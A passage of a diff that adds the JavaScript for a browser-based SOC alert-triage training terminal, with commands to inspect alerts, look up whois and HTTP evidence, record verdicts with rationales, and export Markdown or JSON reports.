+    for (var j = 0; j < filtered.length; j++) {
+      var a2 = filtered[j];
+      var v2 = state.verdicts[a2.id];
+      var status = v2 ? v2.verdict : "Unreviewed";
+      var statusClass = v2 ? ("status-" + v2.verdict.toLowerCase()) : "status-unreviewed";
+      var time = a2.time_detected_utc.replace("T", " ").replace("Z", "");
+      var sevClass = "sev-" + a2.severity.toLowerCase();
+
+      println(
+        padHtml(a2.id, 20, "accent") + "  " +
+        padHtml(time, 19) + "  " +
+        padHtml(a2.severity, 3, sevClass) + "  " +
+        padHtml(status, 12, statusClass) + "  " +
+        escapeHtml(a2.rule_name)
+      );
+    }
+  }
+
+  function cmdInspect(args) {
+    if (args.length < 1) {
+      println('<span class="crit">Usage:</span> inspect &lt;alert-id&gt;');
+      println('<span class="dim">Example: inspect ALT-2026-0412-001</span>');
+      return;
+    }
+    var a = findAlert(args[0]);
+    if (!a) {
+      println('<span class="crit">Alert not found:</span> ' + escapeHtml(args[0]));
+      println('<span class="dim">Run "alerts" to see valid IDs.</span>');
+      return;
+    }
+
+    var v = state.verdicts[a.id];
+    var status = v ? v.verdict : "Unreviewed";
+    var statusClass = v ? ("status-" + v.verdict.toLowerCase()) : "status-unreviewed";
+
+    println('<span class="accent">' + escapeHtml(a.id) + '</span>  <span class="dim">—</span>  ' + escapeHtml(a.rule_name));
+    println('');
+    println('<span class="dim">Source:</span>        ' + escapeHtml(a.source));
+    println('<span class="dim">Detected (UTC):</span> ' + escapeHtml(a.time_detected_utc));
+    println('<span class="dim">Severity:</span>      <span class="' + "sev-" + a.severity.toLowerCase() + '">' + escapeHtml(a.severity) + '</span>');
+    println('<span class="dim">MITRE:</span>         ' + escapeHtml(a.mitre.technique) + ' — ' + escapeHtml(a.mitre.name) + ' (' + escapeHtml(a.mitre.tactic) + ')');
+    println('<span class="dim">Status:</span>        <span class="' + statusClass + '">' + escapeHtml(status) + '</span>');
+    println('');
+    println('<span class="accent">Description</span>');
+    println('  ' + escapeHtml(a.description));
+    println('');
+    println('<span class="accent">Affected Asset</span>');
+    println('  hostname:     ' + escapeHtml(a.asset.hostname));
+    println('  ip:           ' + escapeHtml(a.asset.ip));
+    println('  user:         ' + escapeHtml(a.asset.user));
+    println('  criticality:  ' + escapeHtml(a.asset.criticality));
+    println('');
+    println('<span class="accent">Evidence</span>  <span class="dim">(' + escapeHtml(a.evidence_note) + ')</span>');
+    for (var i = 0; i < a.evidence.length; i++) {
+      println('  <span class="dim">' + escapeHtml(a.evidence[i]) + '</span>');
+    }
+    if (a.evidence_note && a.evidence_note.indexOf("showing") !== -1) {
+      println('  <span class="dim">… more evidence available in the raw log store.</span>');
+    }
+    println('');
+
+    if (a.related_alerts && a.related_alerts.length > 0) {
+      println('<span class="accent">Related Alerts</span>');
+      println('  ' + escapeHtml(a.related_alerts.join(", ")));
+      println('');
+    }
+
+    if (v) {
+      println('<span class="accent">Current Verdict</span>');
+      println('  ' + escapeHtml(v.verdict));
+      println('  Rationale: ' + escapeHtml(v.rationale));
+      println('  Recorded:  ' + escapeHtml(v.at));
+      println('');
+    }
+
+    var notes = state.notes[a.id] || [];
+    if (notes.length > 0) {
+      println('<span class="accent">Investigation Notes</span>');
+      for (var k = 0; k < notes.length; k++) {
+        println('  <span class="dim">[' + escapeHtml(notes[k].at) + ']</span> ' + escapeHtml(notes[k].text));
+      }
+      println('');
+    }
+  }
+
+  function cmdWhois(args) {
+    if (args.length < 1) {
+      println('<span class="crit">Usage:</span> whois &lt;ip&gt;');
+      println('<span class="dim">Example: whois 203.0.113.45</span>');
+      return;
+    }
+    var ip = args[0];
+    var data = WHOIS[ip];
+    if (!data) {
+      println('<span class="crit">No whois record for:</span> ' + escapeHtml(ip));
+      println('<span class="dim">The lab dataset only contains enrichment for IPs referenced in alert evidence.</span>');
+      return;
+    }
+
+    var referencedBy = [];
+    for (var i = 0; i < ALERTS.length; i++) {
+      var a = ALERTS[i];
+      var uses = false;
+      if (a.source_ip === ip) uses = true;
+      if (!uses && a.evidence) {
+        for (var j = 0; j < a.evidence.length; j++) {
+          if (a.evidence[j].indexOf(ip) !== -1) { uses = true; break; }
+        }
+      }
+      if (uses) referencedBy.push(a.id);
+    }
+
+    println('<span class="accent">WHOIS / Enrichment</span>  <span class="dim">' + escapeHtml(ip) + '</span>');
+    println('');
+    println('  ASN:          ' + escapeHtml(data.asn));
+    println('  Org:          ' + escapeHtml(data.org));
+    println('  Country:      ' + escapeHtml(data.country));
+    println('  Abuse:        ' + escapeHtml(data.abuse));
+    println('  rDNS:         ' + escapeHtml(data.rdns));
+    println('  First seen:   ' + escapeHtml(data.first_seen));
+    println('  Last seen:    ' + escapeHtml(data.last_seen));
+    println('  Type:         ' + escapeHtml(data.type));
+    println('  Note:         ' + escapeHtml(data.note));
+    println('');
+    if (referencedBy.length > 0) {
+      println('<span class="accent">Referenced by alerts</span>');
+      println('  ' + escapeHtml(referencedBy.join(", ")));
+    } else {
+      println('<span class="dim">Not referenced by any alert in the current queue.</span>');
+    }
+  }
+
+  function cmdHeaders(args) {
+    if (args.length < 1) {
+      println('<span class="crit">Usage:</span> headers &lt;alert-id&gt;');
+      println('<span class="dim">Example: headers ALT-2026-0412-003</span>');
+      return;
+    }
+    var a = findAlert(args[0]);
+    if (!a) {
+      println('<span class="crit">Alert not found:</span> ' + escapeHtml(args[0]));
+      return;
+    }
+    var log = HTTP_LOGS[a.id];
+    if (!log) {
+      println('<span class="dim">Alert ' + escapeHtml(a.id) + ' does not carry HTTP evidence (' + escapeHtml(a.source) + ' detection).</span>');
+      println('<span class="dim">HTTP evidence is available for: ' + Object.keys(HTTP_LOGS).join(", ") + '</span>');
+      return;
+    }
+
+    println('<span class="accent">HTTP Transaction</span>  <span class="dim">—</span>  ' + escapeHtml(a.id));
+    println('');
+    println('  ' + escapeHtml(log.method) + ' ' + escapeHtml(log.uri) + ' HTTP/1.1');
+    println('  Host: ' + escapeHtml(log.host));
+    println('');
+    println('<span class="accent">Request headers</span>');
+    var keys = Object.keys(log.request_headers);
+    for (var i = 0; i < keys.length; i++) {
+      println('  ' + escapeHtml(keys[i]) + ': ' + escapeHtml(log.request_headers[keys[i]]));
+    }
+    println('');
+    println('<span class="accent">Response</span>');
+    println('  ' + escapeHtml(log.response_status) + ' — ' + escapeHtml(log.response_size) + ' bytes');
+    println('');
+    println('<span class="accent">Indicators</span>');
+    for (var j = 0; j < log.indicators.length; j++) {
+      println('  • ' + escapeHtml(log.indicators[j]));
+    }
+  }
+
+  function cmdVerdict(args) {
+    if (args.length < 3) {
+      println('<span class="crit">Usage:</span> verdict &lt;alert-id&gt; tp|fp|escalate "&lt;rationale&gt;"');
+      println('<span class="dim">The rationale is required and is included in the exported report.</span>');
+      return;
+    }
+    var a = findAlert(args[0]);
+    if (!a) {
+      println('<span class="crit">Alert not found:</span> ' + escapeHtml(args[0]));
+      return;
+    }
+    var verdictRaw = args[1].toLowerCase();
+    var validVerdicts = { tp: "TP", fp: "FP", escalate: "Escalated" };
+    if (!validVerdicts.hasOwnProperty(verdictRaw)) {
+      println('<span class="crit">Invalid verdict:</span> ' + escapeHtml(args[1]));
+      println('<span class="dim">Use one of: tp, fp, escalate</span>');
+      return;
+    }
+    var rationale = args.slice(2).join(" ").trim();
+    if (rationale.length < 4) {
+      println('<span class="crit">Rationale too short.</span> A rationale is required — write one sentence explaining the disposition.');
+      return;
+    }
+
+    var verdict = validVerdicts[verdictRaw];
+    state.verdicts[a.id] = {
+      verdict: verdict,
+      rationale: rationale,
+      at: nowUTC()
+    };
+    saveState();
+    updateStats();
+
+    println('<span class="ok">Verdict recorded.</span>');
+    println('  Alert:      ' + escapeHtml(a.id));
+    println('  Verdict:    ' + escapeHtml(verdict));
+    println('  Rationale:  ' + escapeHtml(rationale));
+    println('  Recorded at: ' + escapeHtml(state.verdicts[a.id].at));
+  }
+
+  function cmdNote(args) {
+    if (args.length < 2) {
+      println('<span class="crit">Usage:</span> note &lt;alert-id&gt; &lt;text&gt;');
+      return;
+    }
+    var a = findAlert(args[0]);
+    if (!a) {
+      println('<span class="crit">Alert not found:</span> ' + escapeHtml(args[0]));
+      return;
+    }
+    var text = args.slice(1).join(" ").trim();
+    if (!text) {
+      println('<span class="crit">Note text is required.</span>');
+      return;
+    }
+    if (!state.notes[a.id]) state.notes[a.id] = [];
+    state.notes[a.id].push({ text: text, at: nowUTC() });
+    saveState();
+    println('<span class="ok">Note added to ' + escapeHtml(a.id) + '.</span>');
+  }
+
+  function cmdStatus() {
+    var c = countVerdicts();
+    println('<span class="accent">Triage summary</span>');
+    println('  Total:       ' + c.total);
+    println('  Unreviewed:  ' + c.unreviewed);
+    println('  TP:          ' + c.tp);
+    println('  FP:          ' + c.fp);
+    println('  Escalated:   ' + c.escalated);
+  }
+
+  function cmdClear() {
+    outputEl.innerHTML = "";
+  }
+
+  function cmdReset() {
+    var confirmed = window.confirm("Clear all verdicts and notes? This cannot be undone.");
+    if (!confirmed) {
+      println('<span class="dim">Reset cancelled.</span>');
+      return;
+    }
+    state = { verdicts: {}, notes: {} };
+    saveState();
+    updateStats();
+    println('<span class="ok">State cleared. All alerts are Unreviewed again.</span>');
+  }
+
+  /* =====================================================================
+     REPORT
+     ===================================================================== */
+
+  function mdEscape(s) {
+    if (s === null || s === undefined || s === "") return "—";
+    return String(s).replace(/\|/g, "\\|").replace(/\r?\n/g, " ").trim() || "—";
+  }
+
+  function buildReportMd() {
+    var c = countVerdicts();
+    var lines = [];
+    lines.push("# SOC Triage Report");
+    lines.push("");
+    lines.push("**Generated:** " + nowUTC());
+    lines.push("**Dataset:** " + DATASET_ID);
+    lines.push("**Dataset note:** " + DATASET_NOTE);
+    lines.push("**Analyst:** SOC L1");
+    lines.push("");
+    lines.push("## Summary");
+    lines.push("");
+    lines.push("- Total alerts: " + c.total);
+    lines.push("- Unreviewed: " + c.unreviewed);
+    lines.push("- TP: " + c.tp);
+    lines.push("- FP: " + c.fp);
+    lines.push("- Escalated: " + c.escalated);
+    lines.push("");
+    lines.push("## Alert Details");
+    lines.push("");
+
+    for (var i = 0; i < ALERTS.length; i++) {
+      var a = ALERTS[i];
+      var v = state.verdicts[a.id];
+      var notes = state.notes[a.id] || [];
+
+      lines.push("### " + a.id + " — " + a.rule_name);
+      lines.push("");
+      lines.push("- **Source:** " + a.source);
+      lines.push("- **Detected (UTC):** " + a.time_detected_utc);
+      lines.push("- **Severity:** " + a.severity);
+      lines.push("- **MITRE:** " + a.mitre.technique + " — " + a.mitre.name + " (" + a.mitre.tactic + ")");
+      lines.push("- **Asset:** " + a.asset.hostname + " (" + a.asset.ip + "), user " + a.asset.user + ", criticality " + a.asset.criticality);
+      lines.push("- **Description:** " + a.description);
+      lines.push("");
+      lines.push("**Evidence:**");
+      lines.push("");
+      lines.push("```");
+      for (var j = 0; j < a.evidence.length; j++) {
+        lines.push(a.evidence[j]);
+      }
+      lines.push("```");
+      lines.push("");
+      lines.push("_(" + a.evidence_note + ")_");
+      lines.push("");
+
+      if (v) {
+        lines.push("**Verdict:** " + v.verdict);
+        lines.push("");
+        lines.push("- Rationale: " + v.rationale);
+        lines.push("- Recorded: " + v.at);
+        lines.push("");
+      } else {
+        lines.push("**Verdict:** Unreviewed");
+        lines.push("");
+      }
+
+      if (notes.length > 0) {
+        lines.push("**Investigation notes:**");
+        lines.push("");
+        for (var k = 0; k < notes.length; k++) {
+          lines.push("- `[" + notes[k].at + "]` " + notes[k].text);
+        }
+        lines.push("");
+      }
+    }
+
+    lines.push("## Recommendations");
+    lines.push("");
+    var escalated = [];
+    var tps = [];
+    var fps = [];
+    for (var m = 0; m < ALERTS.length; m++) {
+      var vv = state.verdicts[ALERTS[m].id];
+      if (!vv) continue;
+      if (vv.verdict === "Escalated") escalated.push(ALERTS[m].id);
+      else if (vv.verdict === "TP") tps.push(ALERTS[m].id);
+      else if (vv.verdict === "FP") fps.push(ALERTS[m].id);
+    }
+    if (escalated.length > 0) {
+      lines.push("- Escalated alerts require immediate attention from the incident handler: " + escalated.join(", "));
+    }
+    if (tps.length > 0) {
+      lines.push("- Confirm containment and closure evidence for the TP alerts: " + tps.join(", "));
+    }
+    if (fps.length > 0) {
+      lines.push("- File tuning requests for the FP alerts so the detection does not fire on the same benign pattern: " + fps.join(", "));
+    }
+    if (escalated.length === 0 && tps.length === 0 && fps.length === 0) {
+      lines.push("- No verdicts have been recorded yet. Complete triage before issuing recommendations.");
+    }
+    lines.push("- Review the VPN gateway configuration for MFA enforcement on all sessions.");
+    lines.push("- Re-baseline the FIN-WS-07 DNS and egress profile after remediation.");
+    lines.push("");
+    lines.push("---");
+    lines.push("");
+    lines.push("_Exported from SOC Triage Terminal. No verdicts were pre-filled; every disposition was recorded by the analyst after inspection._");
+    lines.push("");
+    return lines.join("\n");
+  }
+
+  function buildReportJson() {
+    var c = countVerdicts();
+    var payload = {
+      generated_at: nowUTC(),
+      dataset: DATASET_ID,
+      dataset_note: DATASET_NOTE,
+      analyst: "SOC L1",
+      summary: c,
+      alerts: []
+    };
+    for (var i = 0; i < ALERTS.length; i++) {
+      var a = ALERTS[i];
+      payload.alerts.push({
+        id: a.id,
+        rule_name: a.rule_name,
+        source: a.source,
+        time_detected_utc: a.time_detected_utc,
+        severity: a.severity,
+        mitre: a.mitre,
+        asset: a.asset,
+        description: a.description,
+        evidence: a.evidence,
+        evidence_note: a.evidence_note,
+        related_alerts: a.related_alerts,
+        source_ip: a.source_ip,
+        verdict: state.verdicts[a.id] || null,
+        notes: state.notes[a.id] || []
+      });
+    }
+    return JSON.stringify(payload, null, 2);
+  }
+
+  function download(filename, content, mime) {
+    var blob = new Blob([content], { type: mime });
+    var url = URL.createObjectURL(blob);
+    var a = document.createElement("a");
+    a.href = url;
+    a.download = filename;
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    setTimeout(function () { URL.revokeObjectURL(url); }, 1000);
+  }
+
+  function cmdReport() {
+    var md = buildReportMd();
+    var lines = md.split("\n");
+    for (var i = 0; i < lines.length; i++) {
+      println(escapeHtml(lines[i]) || "&nbsp;");
+    }
+  }
+
+  function cmdExport(args) {
+    var which = args[0] ? args[0].toLowerCase() : "both";
+    var stamp = dateStamp();
+
+    if (which === "md") {
+      download("soc-triage-report-" + stamp + ".md", buildReportMd(), "text/markdown;charset=utf-8");
+      println('<span class="ok">Exported:</span> soc-triage-report-' + stamp + '.md');
+    } else if (which === "json") {
+      download("soc-triage-report-" + stamp + ".json", buildReportJson(), "application/json;charset=utf-8");
+      println('<span class="ok">Exported:</span> soc-triage-report-' + stamp + '.json');
+    } else {
+      download("soc-triage-report-" + stamp + ".md", buildReportMd(), "text/markdown;charset=utf-8");
+      download("soc-triage-report-" + stamp + ".json", buildReportJson(), "application/json;charset=utf-8");
+      println('<span class="ok">Exported:</span> soc-triage-report-' + stamp + '.md and .json');
+    }
+    println('<span class="dim">Files downloaded by the browser. Check your Downloads folder.</span>');
+  }
+
+  /* =====================================================================
+     DISPATCH
+     ===================================================================== */
+
+  var COMMANDS = {
+    help: cmdHelp,
+    alerts: cmdAlerts,
+    inspect: cmdInspect,
+    whois: cmdWhois,
+    headers: cmdHeaders,
+    verdict: cmdVerdict,
+    note: cmdNote,
+    status: cmdStatus,
+    report: cmdReport,
+    export: cmdExport,
+    clear: cmdClear,
+    reset: cmdReset
+  };
+
+  function execute(line) {
+    var tokens = tokenize(line);
+    if (tokens.length === 0) return;
+    var cmd = tokens[0].toLowerCase();
+    var args = tokens.slice(1);
+    if (COMMANDS[cmd]) {
+      COMMANDS[cmd](args);
+    } else {
+      println('<span class="crit">Unknown command:</span> ' + escapeHtml(cmd));
+      println('<span class="dim">Type "help" to see the command list.</span>');
+    }
+    printBlank();
+  }
+
+  /* =====================================================================
+     INPUT HANDLING
+     ===================================================================== */
+
+  function handleKey(e) {
+    if (e.key === "Enter") {
+      var line = inputEl.value.trim();
+      if (!line) return;
+      history.push(line);
+      historyIndex = -1;
+      inputEl.value = "";
+      println('<span class="prompt-echo">soc@triage:~$</span> ' + escapeHtml(line));
+      execute(line);
+      e.preventDefault();
+    } else if (e.key === "ArrowUp") {
+      if (history.length > 0 && historyIndex < history.length - 1) {
+        historyIndex++;
+        inputEl.value = history[history.length - 1 - historyIndex];
+        setTimeout(function () { inputEl.setSelectionRange(inputEl.value.length, inputEl.value.length); }, 0);
+      }
+      e.preventDefault();
+    } else if (e.key === "ArrowDown") {
+      if (historyIndex > 0) {
+        historyIndex--;
+        inputEl.value = history[history.length - 1 - historyIndex];
+      } else {
+        historyIndex = -1;
+        inputEl.value = "";
+      }
+      e.preventDefault();
+    } else if (e.key === "l" && e.ctrlKey) {
+      cmdClear();
+      e.preventDefault();
+    } else if (e.key === "Tab") {
+      e.preventDefault();
+      var val = inputEl.value;
+      if (!val || val.indexOf(" ") !== -1) return;
+      var lower = val.toLowerCase();
+      var matches = Object.keys(COMMANDS).filter(function (c) { return c.indexOf(lower) === 0; });
+      if (matches.length === 1) {
+        inputEl.value = matches[0] + " ";
+      } else if (matches.length > 1) {
+        println('<span class="dim">' + escapeHtml(matches.join("  ")) + '</span>');
+      }
+    }
+  }
+
+  inputEl.addEventListener("keydown", handleKey);
+  document.getElementById("terminal-window").addEventListener("click", function (e) {
+    if (e.target.tagName !== "INPUT" && window.getSelection().toString() === "") {
+      inputEl.focus();
+    }
+  });
+
+  /* =====================================================================
+     INIT
+     ===================================================================== */
+
+  showBanner();
+  updateStats();
+  inputEl.focus();
+
+})();
+</script>
+</body>
+</html>
